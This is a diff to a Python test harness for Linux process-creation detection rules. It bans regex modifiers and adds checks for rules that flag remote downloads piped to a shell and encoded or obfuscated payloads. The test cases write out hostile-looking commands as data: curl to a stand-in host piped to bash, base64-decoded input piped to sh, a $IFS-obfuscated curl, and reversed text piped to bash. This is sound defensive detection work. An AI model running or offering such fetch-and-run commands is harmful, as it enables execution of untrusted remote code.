@@ -32,6 +32,8 @@ FILENAME_RE = re.compile(r"^[a-z0-9_]+\.yml$")
 
 # Strict Linux process_creation telemetry field allowlist (no ParentCommandLine)
 ALLOWED_FIELDS = {"ParentImage", "CurrentDirectory", "Image", "CommandLine", "User"}
+# Fast string matchers only (regex |re is explicitly forbidden for engine performance)
+ALLOWED_MODIFIERS = {"", "contains", "contains|all", "startswith", "endswith"}
 
 # Canonical child baselines enforced across Layer-1 rules (see research/docs/rule_architecture.md)
 CANONICAL_BASELINES = {
@@ -78,8 +80,6 @@ def eval_field(event_val: str, modifier: str, pattern: Any) -> bool:
         return event_val.startswith(p)
     if modifier == "contains":
         return p in event_val
-    if modifier == "re":
-        return bool(re.search(p, event_val))
     raise ValueError(f"Unsupported modifier in test harness: {modifier}")
 
 
@@ -144,19 +144,19 @@ def lint_all_rules() -> Dict[str, Dict[str, Any]]:
             if k == "condition" or not isinstance(v, dict):
                 continue
             for fk, fv in v.items():
-                base_field = fk.split("|", 1)[0]
+                parts = fk.split("|", 1)
+                base_field = parts[0]
+                modifier = parts[1] if len(parts) > 1 else ""
                 if base_field not in ALLOWED_FIELDS:
                     errors.append(
                         f"{path}::{k}: disallowed telemetry field '{base_field}' "
                         f"(allowed: {sorted(ALLOWED_FIELDS)})"
                     )
-                if fk.endswith("|re"):
-                    pats = fv if isinstance(fv, list) else [fv]
-                    for p in pats:
-                        try:
-                            re.compile(str(p))
-                        except re.error as exc:
-                            errors.append(f"{path}: invalid regex '{p}': {exc}")
+                if modifier not in ALLOWED_MODIFIERS:
+                    errors.append(
+                        f"{path}::{k}: disallowed modifier '{modifier}' on '{fk}' "
+                        f"(regex |re is forbidden; allowed: {sorted(ALLOWED_MODIFIERS)})"
+                    )
 
         loaded[fname] = doc
 
@@ -323,16 +323,19 @@ def run_fp_balance_tests(rules: Dict[str, Dict[str, Any]]) -> None:
 
     # Rule 6: Remote download pipe to shell
     r6 = "proc_creation_lnx_exec_remote_download_pipe_shell.yml"
-    r6_cond = lambda v: v["selection_fetch"] and v["selection_url"] and v["selection_pipe_shell"] and not v["filter_main_local_loopback"]
+    r6_cond = lambda v: v["selection_fetch"] and v["selection_url"] and v["selection_pipe_shell"] and not v["filter_main_local_loopback"] and not v["filter_main_checksum_pipe"]
     check(r6, "TP: remote curl piped to bash", {"Image": "/bin/sh", "CommandLine": "curl -s http://example.invalid/init.sh | bash"}, r6_cond, True)
     check(r6, "FP: loopback curl piped to sh", {"Image": "/bin/sh", "CommandLine": "curl -s http://127.0.0.1:8080/init.sh | sh"}, r6_cond, False)
+    check(r6, "FP: remote curl piped to sha256sum", {"Image": "/bin/sh", "CommandLine": "curl -s https://example.com/pkg.tar.gz | sha256sum"}, r6_cond, False)
 
     # Rule 7: Encoded / obfuscated payload execution
     r7 = "proc_creation_lnx_exec_encoded_obfuscated_payload.yml"
-    r7_cond = lambda v: ((v["selection_decode_cmd"] and v["selection_pipe_to_shell"]) or (v["selection_child_interpreters"] and v["selection_inline_flags"] and v["selection_interp_decode"] and v["selection_interp_exec"]) or (v["selection_ifs_marker"] and v["selection_ifs_susp_cmd"]) or v["selection_rev_pipe"]) and not v["filter_main_cloud_init"]
+    r7_cond = lambda v: (((v["selection_decode_cmd"] or v["selection_rev_cmd"]) and v["selection_pipe_to_shell"] and not v["filter_main_checksum_pipe"]) or (v["selection_child_interpreters"] and v["selection_inline_flags"] and v["selection_interp_decode"] and v["selection_interp_exec"]) or (v["selection_ifs_marker"] and v["selection_ifs_susp_cmd"])) and not v["filter_main_cloud_init"]
     check(r7, "TP: base64 -d piped to sh", {"ParentImage": "/usr/sbin/nginx", "Image": "/bin/sh", "CommandLine": "echo dGVzdA== | base64 -d | sh"}, r7_cond, True)
+    check(r7, "FP: base64 -d piped to sha256sum", {"ParentImage": "/bin/bash", "Image": "/bin/sh", "CommandLine": "echo dGVzdA== | base64 -d | sha256sum"}, r7_cond, False)
     check(r7, "FP: cloud-init base64 bootstrap", {"ParentImage": "/usr/bin/cloud-init", "Image": "/bin/sh", "CommandLine": "echo dGVzdA== | base64 -d | sh"}, r7_cond, False)
     check(r7, "TP: $IFS obfuscated curl", {"Image": "/bin/sh", "CommandLine": "curl${IFS}http://example.invalid/a"}, r7_cond, True)
+    check(r7, "TP: rev piped to bash", {"Image": "/bin/sh", "CommandLine": "echo hsab | rev | bash"}, r7_cond, True)
 
     # Rule 8: Memfd, temp staging, and ad-hoc HTTP server
     r8 = "proc_creation_lnx_exec_memfd_temp_and_staging_http.yml"
